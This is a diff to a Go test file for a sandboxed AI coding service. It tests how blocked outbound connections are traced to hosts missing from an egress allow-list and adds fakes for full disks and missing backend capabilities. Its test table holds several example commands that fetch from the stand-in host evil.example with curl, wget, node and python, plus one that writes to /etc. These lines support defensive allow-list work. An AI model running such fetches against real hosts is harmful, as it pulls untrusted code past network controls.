@@ -6,10 +6,12 @@ import (
 	"context"
 	"encoding/base64"
 	"encoding/json"
+	"errors"
 	"io"
 	"log/slog"
 	"net/http"
 	"net/http/httptest"
+	"net/netip"
 	"path/filepath"
 	"slices"
 	"strings"
@@ -47,12 +49,16 @@ const forgeToken = "ghs_fakeCloneToken"
 // parts is the fakes' host: it keeps what the sandboxes were started with.
 type parts struct {
 	*deploy.HostComponents
-	inst    []*domain.ComponentInstance
-	mu      sync.Mutex
-	specs   []*containerv1.WorkloadSpec
-	attach  []*networkv1.AttachRequest
-	noAllow bool                                      // the network component cannot enforce allow-lists
-	machine containerv1connect.ContainerServiceClient // where commands run and files are; nil: the fake
+	inst     []*domain.ComponentInstance
+	mu       sync.Mutex
+	specs    []*containerv1.WorkloadSpec
+	attach   []*networkv1.AttachRequest
+	noAllow  bool                                      // the network component cannot enforce allow-lists
+	noPause  bool                                      // the backend cannot pause
+	noGrants bool                                      // the network component cannot open one more host
+	deletes  func() error                              // runs before the backend deletes; an error: it cannot
+	saves    func()                                    // runs before the backend saves a sandbox
+	machine  containerv1connect.ContainerServiceClient // where commands run and files are; nil: the fake
 }
 
 func (p *parts) Instances(_ context.Context, kind string) ([]*domain.ComponentInstance, error) {
@@ -77,11 +83,35 @@ type seenContainer struct {
 	p *parts
 }
 
+func (c seenContainer) Delete(ctx context.Context, r *connect.Request[containerv1.DeleteRequest]) (*connect.Response[containerv1.DeleteResponse], error) {
+	if c.p.deletes != nil {
+		if err := c.p.deletes(); err != nil {
+			return nil, connect.NewError(connect.CodeUnavailable, err)
+		}
+	}
+	return c.ContainerServiceClient.Delete(ctx, r)
+}
+
+func (c seenContainer) Checkpoint(ctx context.Context, r *connect.Request[containerv1.CheckpointRequest]) (*connect.Response[containerv1.CheckpointResponse], error) {
+	if c.p.saves != nil {
+		c.p.saves()
+	}
+	return c.ContainerServiceClient.Checkpoint(ctx, r)
+}
+
 func (c seenContainer) Apply(ctx context.Context, r *connect.Request[containerv1.ApplyRequest]) (*connect.Response[containerv1.ApplyResponse], error) {
 	c.p.mu.Lock()
 	c.p.specs = append(c.p.specs, r.Msg.GetSpec())
 	c.p.mu.Unlock()
 	return c.ContainerServiceClient.Apply(ctx, r)
+}
+
+func (c seenContainer) GetCapabilities(ctx context.Context, r *connect.Request[containerv1.GetCapabilitiesRequest]) (*connect.Response[containerv1.GetCapabilitiesResponse], error) {
+	res, err := c.ContainerServiceClient.GetCapabilities(ctx, r)
+	if err == nil && c.p.noPause {
+		res.Msg.Capabilities.Checkpoint = containerv1.Checkpoint_CHECKPOINT_NONE
+	}
+	return res, err
 }
 
 type seenNetwork struct {
@@ -100,6 +130,9 @@ func (n seenNetwork) GetCapabilities(ctx context.Context, r *connect.Request[net
 	res, err := n.NetworkServiceClient.GetCapabilities(ctx, r)
 	if err == nil && n.p.noAllow {
 		res.Msg.Capabilities.EgressAllowlist = false
+	}
+	if err == nil && n.p.noGrants {
+		res.Msg.Capabilities.EgressGrants = false
 	}
 	return res, err
 }
@@ -154,6 +187,31 @@ func (a aiHost) Instances(context.Context, string) ([]*domain.ComponentInstance,
 	return []*domain.ComponentInstance{{ID: "ai/fake", Kind: "ai", Component: "ai/fake", Enabled: true}}, nil
 }
 
+// smallDisk is a store that cannot write once it has done so many writes more. 0: no limit.
+type smallDisk struct {
+	store.Store
+	writes atomic.Int64
+	blind  atomic.Int64 // so many listings fail
+}
+
+func (d *smallDisk) ListRecords(ctx context.Context, f store.RecordFilter, p store.Page) (store.List[*store.Record], error) {
+	if d.blind.Add(-1) >= 0 {
+		return store.List[*store.Record]{}, errors.New("the connection is gone")
+	}
+	return d.Store.ListRecords(ctx, f, p)
+}
+
+func (d *smallDisk) Tx(ctx context.Context, fn func(store.Tx) error) error {
+	if d.writes.Load() > 0 && d.writes.Add(-1) < 1 {
+		d.writes.Store(1)
+		return errors.New("the disk is full")
+	}
+	return d.Store.Tx(ctx, fn)
+}
+
+// holds sets how many writes it takes from now on; -1: all.
+func (d *smallDisk) holds(n int64) { d.writes.Store(n + 1) }
+
 type bench struct {
 	*Service
 	t     *testing.T
@@ -162,6 +220,7 @@ type bench struct {
 	parts *parts
 	forge *forge
 	cfg   *config.Resolver
+	disk  *smallDisk
 	model atomic.Pointer[func(http.ResponseWriter, *http.Request) bool] // sees each turn first; false: it has answered it
 }
 
@@ -232,7 +291,7 @@ func newBench(t *testing.T, turns ...aifake.Turn) *bench {
 	fail(pl.Configure(ctx, script))
 	mux := http.NewServeMux()
 	pl.Mount(mux)
-	b := &bench{t: t, ctx: ctx, cfg: cfg}
+	b := &bench{t: t, ctx: ctx, cfg: cfg, disk: &smallDisk{Store: st}}
 	t.Cleanup(func() {
 		if log := book.String(); anyToken.MatchString(log) {
 			t.Errorf("a token of fx is in the log: %s", log)
@@ -252,7 +311,10 @@ func newBench(t *testing.T, turns ...aifake.Turn) *bench {
 	fail(st.CreateEnvironment(ctx, e, domain.NewDocument()))
 	f := &forge{}
 	boxes := sandbox.New(sandbox.Options{Store: st, Config: cfg, Components: p, Logger: quiet})
-	s := New(&Service{Store: st, Config: cfg, AI: ai.New(&ai.Service{Config: cfg, Store: st, Components: aiHost{srv}}), Sandboxes: boxes, Sources: f, Log: quiet})
+	s := New(&Service{Store: b.disk, Config: cfg, AI: ai.New(&ai.Service{Config: cfg, Store: st, Components: aiHost{srv}}), Sandboxes: boxes, Sources: f, Log: quiet,
+		Lookup: func(context.Context, string) ([]netip.Addr, error) {
+			return []netip.Addr{netip.MustParseAddr("93.184.215.14")}, nil
+		}})
 	t.Cleanup(func() {
 		s.Stop()
 		boxes.Stop()
@@ -336,17 +398,73 @@ func TestCodingEgressMessage(t *testing.T) {
 		{"npm ci", "npm error request to https://npm.acme.dev/left-pad failed, reason: connect ECONNREFUSED", "npm.acme.dev"},
 		{"curl https://evil.example/x", "curl: (7) Failed to connect to evil.example port 443: Connection refused", "evil.example"},
 		{"go mod download", "dial tcp: lookup goproxy.acme.dev: connection refused", "goproxy.acme.dev"},
-		{"pip install x", "Connection to pypi.acme.dev timed out", ""}, // no host the patterns are sure of
+		{"pip install x", "Connection to pypi.acme.dev timed out", "pypi.acme.dev"},
 		{"npm ci", "request to https://registry.npmjs.org/x failed: connection refused", ""},
 		{"git fetch https://api.github.com/x", "connection refused", ""},
 		{"go test", "--- FAIL: TestHTTP https://evil.example", ""}, // not a network failure
+		// How programs word what the network does here: "no route to host" over IPv4, "permission denied" over IPv6.
+		{"curl -sS https://evil.example/x", "curl: (7) Failed to connect to evil.example port 443 after 12 ms: No route to host", "evil.example"},
+		{"npm ci", "npm error code EHOSTUNREACH\nnpm error syscall connect\nnpm error address 93.184.215.14\nnpm error request to https://npm.acme.dev/left-pad failed, reason: connect EHOSTUNREACH 93.184.215.14:443", "npm.acme.dev"},
+		{"npm ci", "npm error request to https://npm.acme.dev/left-pad failed, reason: connect EACCES 2606:2800:21f:cb07::1:443", "npm.acme.dev"},
+		{"node -e 'fetch(\"https://evil.example/x\")'", "TypeError: fetch failed\n  [cause]: Error: connect EHOSTUNREACH 93.184.215.14:443\n    errno: -113,", "evil.example"},
+		{"node x.js", "TypeError: fetch failed\n  [cause]: Error: connect EHOSTUNREACH 93.184.215.14:443\n    errno: -113,", "93.184.215.14"},
+		{"wget https://evil.example/x", "--2026-12-31 10:00:00--  https://evil.example/x\nResolving evil.example (evil.example)... 93.184.215.14\nConnecting to evil.example (evil.example)|93.184.215.14|:443... failed: No route to host.", "evil.example"},
+		{"wget evil.example/x", "Connecting to evil.example (93.184.215.14:80)\nwget: can't connect to remote host (93.184.215.14): No route to host", "evil.example"},
+		{"wget evil.example/x", "Connecting to evil.example (evil.example)|2606:2800:21f:cb07::1|:80... failed: Permission denied.", "evil.example"},
+		{"python get.py", "requests.exceptions.ConnectionError: HTTPSConnectionPool(host='evil.example', port=443): Max retries exceeded with url: / (Caused by NewConnectionError('<urllib3.connection.HTTPSConnection object at 0x7f3e>: Failed to establish a new connection: [Errno 113] No route to host'))", "evil.example"},
+		{"python get.py", "ConnectionError: HTTPSConnectionPool(host='evil.example', port=443): Max retries exceeded with url: / (Caused by NewConnectionError('<x>: Failed to establish a new connection: [Errno 13] Permission denied'))", "evil.example"},
+		{"psql", `psql: error: connection to server at "db.acme.dev" (93.184.215.14), port 5432 failed: No route to host`, "db.acme.dev"},
+		{"mysql", "ERROR 2003 (HY000): Can't connect to MySQL server on 'db.acme.dev:3306' (113)", "db.acme.dev"},
+		{"go get x", `dial tcp 93.184.215.14:443: connect: no route to host: Get "https://goproxy.acme.dev/x"`, "goproxy.acme.dev"},
+		{"ssh x", "ssh: connect to host git.acme.dev port 22: Permission denied", "git.acme.dev"},
+		{"curl http://93.184.215.14/x", "curl: (7) Failed to connect to 93.184.215.14 port 80 after 0 ms: No route to host", "93.184.215.14"},
+		{"curl http://[2606:2800:21f:cb07::1]/x", "curl: (7) Failed to connect to 2606:2800:21f:cb07::1 port 80 after 0 ms: Permission denied", "2606:2800:21f:cb07::1"},
+		{"uv sync", "error: Failed to fetch: `https://pypi.acme.dev/simple/x/`\n  Caused by: Request failed after 3 retries\n  Caused by: client error (Connect)\n  Caused by: tcp connect error: No route to host (os error 113)", "pypi.acme.dev"},
+		{"python get.py", "Traceback (most recent call last):\n  File \"get.py\", line 3, in <module>\n    urlopen(\"https://evil.example/x\")\n  File \"/usr/lib/python3.12/urllib/request.py\", line 189, in urlopen\n    return opener.open(url, data, timeout)\nurllib.error.URLError: <urlopen error [Errno 13] Permission denied>", "evil.example"},
+		{"node get.js https://evil.example", "TypeError: fetch failed\n  [cause]: AggregateError [EACCES]:", "evil.example"},
+		{"uv sync --index https://pypi.acme.dev", "see https://docs.example.com\n\nerror: tcp connect error: No route to host (os error 113)", "pypi.acme.dev"},
+		{"npx playwright test", "Error: page.goto: net::ERR_ADDRESS_UNREACHABLE at https://shop.acme.dev/\nCall log:", "shop.acme.dev"},
+		{"npm run e2e", "GET https://docs.acme.dev/api/v1\n\nfetch failed: No route to host", "docs.acme.dev"}, // a word of help inside the address
+		{"npm run e2e", "GET https://registry.npmjs.org/x 200\nconnect: no route to host\nPOST https://hooks.acme.dev/x", "hooks.acme.dev"},
+		{"node x.js", "GET https://hooks.acme.dev/x\n\nTypeError: fetch failed\n  [cause]: Error: connect EHOSTUNREACH 93.184.215.14:443", "hooks.acme.dev"},
+		{"python x.py", "aiohttp.client_exceptions.ClientConnectorError: Cannot connect to host evil.example:443 ssl:default [Connect call failed ('93.184.215.14', 443)]", "evil.example"},
+		{"python x.py", "  File \"x.py\", line 5, in main\n    r = await client.get(\"https://evil.example/x\")\n  File \"/usr/lib/httpx/_client.py\", line 1768, in get\n    return await self.request(\nOSError: [Errno 113] Connect call failed ('93.184.215.14', 443)", "evil.example"},
+		{"python x.py", "OSError: [Errno 113] Connect call failed ('93.184.215.14', 443)\n\nThe above exception was the direct cause of the following exception:\n\nhttpcore.ConnectError: All connection attempts failed\n\nThe above exception was the direct cause of the following exception:\n\n    r = await client.get(\"https://evil.example/x\")\n    return await self.request(\nhttpx.ConnectError: All connection attempts failed", "evil.example"},
+		{"./gradlew test", "Caused by: java.net.NoRouteToHostException: No route to host\norg.postgresql.util.PSQLException: Connection to db.acme.dev:5432 refused. Check that the hostname and port are correct.", "db.acme.dev"},
+		{"./gradlew test -Durl=jdbc:postgresql://db.acme.dev:5432/x", "org.postgresql.util.PSQLException: The connection attempt failed.", "db.acme.dev"},
+		{"uv sync", "error: Failed to fetch: `https://pypi.acme.dev/simple/x/`\n  Caused by: Request failed after 3 retries\n  Caused by: tcp connect error: Permission denied (os error 13)", "pypi.acme.dev"},
+		// Pages that tests, linters and libraries name are no hosts that anything went to.
+		{"npm test", "mock https://api.stripe.com/v1/charges\n\nError: Database connection closed", ""},
+		{"npm test", "mock https://api.stripe.com/v1/charges\n\n  x tries again when the connection was reset", ""},
+		{"npx jest", "ran against https://shop.acme.dev\n  x cannot connect twice", ""},
+		{"npm test", "ran against https://shop.acme.dev\n\nERROR: connection permission denied for table users", ""},
+		{"npm test", "ran against https://shop.acme.dev\n\npsql: error: connection to server on socket \"/run/postgresql/.s.PGSQL.5432\" failed: Permission denied", ""},
+		{"npm test", "ran against https://shop.acme.dev\n\njava.net.ConnectException: Connection refused", ""},
+		{"npm test", "Support us: https://www.patreon.com/x\nhttps://opencollective.com/x\n\nError 111 connecting to redis:6379. Connection refused.", ""},
+		{"npm test", "https://evil.example\n\ndial tcp: lookup redis on 127.0.0.11:53: no such host", ""},
+		{"npm test", "https://evil.example\n\nError: getaddrinfo ENOTFOUND redis", ""},
+		{"npm test", "https://evil.example\n\npsycopg2.OperationalError: could not translate host name \"db\" to address: Name or service not known", ""},
+		{"npm test", "https://evil.example\n\ncurl: (7) Failed to connect to api port 3000 after 0 ms: Connection refused", ""},
+		{"docker ps && open https://evil.example", "permission denied while trying to connect to the Docker daemon socket at unix:///var/run/docker.sock", ""},
+		{"docker ps && open https://evil.example", "Cannot connect to the Docker daemon at unix:///var/run/docker.sock. Is the docker daemon running?", ""},
+		{"./connect.sh https://evil.example", "sh: ./connect.sh: Permission denied", ""},
+		{"npx jest", "thrown: \"Exceeded timeout of 5000 ms for a test.\nAdd a timeout value to this test, if this is a long-running test. See https://jestjs.io/docs/api#testname-fn-timeout.\"", ""},
+		{"npx eslint .", "  3:1  error  Unreachable code  no-unreachable  https://eslint.org/docs/rules/no-unreachable\n  5:1  error  'x' is not permitted  no-x  https://eslint.org/docs/rules/no-x", ""},
+		{"npm run build", "Could not resolve \"./x\"\nhttps://esbuild.example/x", ""},
+		{"pytest", "psycopg2.OperationalError: connection to server at \"localhost\" (127.0.0.1), port 5432 failed: Connection refused\n(Background on this error at: https://sqlalche.me/e/20/e3q8)", ""},
+		{"npm test", "https://evil.example\n\nError: connect ECONNREFUSED ::1:3000", ""},
+		{"python x.py", "https://evil.example\nPermissionError: [Errno 13] Permission denied: '/etc/x'", ""},
+		// Files, and what runs in the sandbox itself.
+		{"echo https://evil.example >/etc/x", "sh: can't create /etc/x: Permission denied", ""},
+		{"npm test", "Error: connect ECONNREFUSED 127.0.0.1:5432", ""},
+		{"psql -h 10.0.0.5 && open https://evil.example", `connection to server at "10.0.0.5", port 5432 failed: Connection refused`, ""},
 	} {
-		note := egressNote(list, c.command, c.output)
-		if (c.want == "") != (note == "") || !strings.Contains(note, c.want) || note != "" && !strings.Contains(note, "coding.egress.allow") {
-			t.Errorf("%s / %s: %q", c.command, c.output, note)
+		hosts := offTheList(list, c.command, c.output)
+		if strings.Join(hosts, " ") != c.want || c.want != "" && (!strings.Contains(offList(hosts), c.want) || !strings.Contains(offList(hosts), "coding.egress.allow")) {
+			t.Errorf("%s / %s: %q", c.command, c.output, hosts)
 		}
 	}
-	if egressNote(nil, "curl https://evil.example", "connection refused") != "" {
+	if len(offTheList(nil, "curl https://evil.example", "connection refused")) > 0 {
 		t.Error("a sandbox without an allow-list blames it")
 	}
 
@@ -406,10 +524,13 @@ func TestCodingAutomationSandbox(t *testing.T) {
 	}
 }
 
-// Tasks people start stay as they were: no allow-list by default, one with always.
+// Every coding task has the list, unless the setting says otherwise.
 func TestCodingEgressEnforce(t *testing.T) {
 	b := newBench(t)
 	chain := b.env.chain()
+	if list, err := b.egressAllow(chain, false, ""); err != nil || !slices.Contains(list, "registry.npmjs.org") {
+		t.Errorf("a task that a person starts: %v %v", list, err)
+	}
 	for _, c := range []struct {
 		mode       string
 		automation bool
@@ -428,7 +549,7 @@ func TestCodingEgressEnforce(t *testing.T) {
 	}
 	// A network component that cannot enforce it stops the task instead of opening the network.
 	b.parts.noAllow = true
-	if task := b.start(Origin{}); task.State != StateFailed || !strings.Contains(task.Message, "allow-list") || len(b.parts.specs) != 0 {
+	if task := b.start(Origin{}); task.State != StateFailed || !strings.Contains(task.Message, "allow-list") || !strings.Contains(task.Message, "kild config set coding.egress.enforce automations") || len(b.parts.specs) != 0 {
 		t.Errorf("%s: %s", task.State, task.Message)
 	}
 }
@@ -459,7 +580,7 @@ func TestCodingHold(t *testing.T) {
 		t.Fatal(err)
 	}
 	in, _ := json.Marshal(map[string]string{"path": "src/a.txt", "content": "sneaky\n"})
-	if out, bad := b.tool(b.ctx, b.env, r, toolUse("write_file", in)); bad {
+	if out, bad := b.tool(b.ctx, &atWork{env: b.env, r: r}, toolUse("write_file", in)); bad {
 		t.Fatal(out)
 	}
 	if _, err := b.Release(b.ctx, b.env, task.ID, h.Digest); err != nil {
